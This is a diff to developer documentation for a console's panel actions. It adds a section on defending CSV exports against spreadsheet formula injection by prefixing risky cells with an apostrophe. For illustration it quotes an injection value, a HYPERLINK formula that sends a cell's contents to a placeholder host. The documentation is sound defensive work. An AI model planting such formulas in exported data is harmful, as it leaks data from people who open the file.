@@ -640,9 +640,18 @@ The 7-argument constructor, `PanelAction(id, label, confirmation, arguments, cal
   `application/json`, the page showing JSON in its xref:dev-console.adoc#json-viewer[JSON viewer], or
   `ActionResult.CSV`, `text/csv`, which the page shows as text with a *Download* button: the body
   saved by the browser as `<action id>-<yyyyMMdd-HHmmss>.csv` (the id's characters outside `[A-Za-z0-9._-]` replaced
-  by `-`), without a request. The Mansart Data panel's *Export CSV* answers so. `ActionResult.SQL`,
-  `application/sql`, is a script shown the same way and saved as `<action id>-<yyyyMMdd-HHmmss>.sql`,
-  such as the DDL of the Noether Persistence panel.
+  by `-`), without a request. The Mansart Data panel's *Export CSV* answers so, and so do the Noether Persistence
+  panel's *Export CSV* and *Export the page*. The page saves the body as it is.
+  [[csv-formulas]]*A text that reads as a formula.* A cell holding a value a user of the application stored, such as
+  `=HYPERLINK("http://x/?d="&A1,"click")`, would run as a formula in the spreadsheet that opens the file. So those
+  panels, and the page's xref:dev-console.adoc#rows-table[*Copy as CSV*], write a text with a `'` first when it starts
+  with `=`, `+`, `-`, `@`, their fullwidth forms `＝＋－＠`, a tab or a carriage return, after any characters up to
+  U+0020 and apostrophes; the spreadsheet then shows it as text. The usual quoting follows:
+  `"'=HYPERLINK(""http://x/?d=""&A1,""click"")"`. Only a text: a number or a boolean is never changed, `-5` stays
+  `-5`, while `-1` stored as text is written `'-1`; `NaN` and the infinities, which are no numbers in CSV, are written
+  as text, `'-Infinity`. The header is text too. A panel that writes such values as CSV applies the same rule.
+  `ActionResult.SQL`, `application/sql`, is a script shown the same way and saved as
+  `<action id>-<yyyyMMdd-HHmmss>.sql`, such as the DDL of the Noether Persistence panel.
 * `error` is `true` when the call went through but its outcome is an error of the action's target, such as a tool
   returning `isError`; it is distinct from an exception `call` throws, which stays the usual `500` with the
   exception's simple class name, never its message.
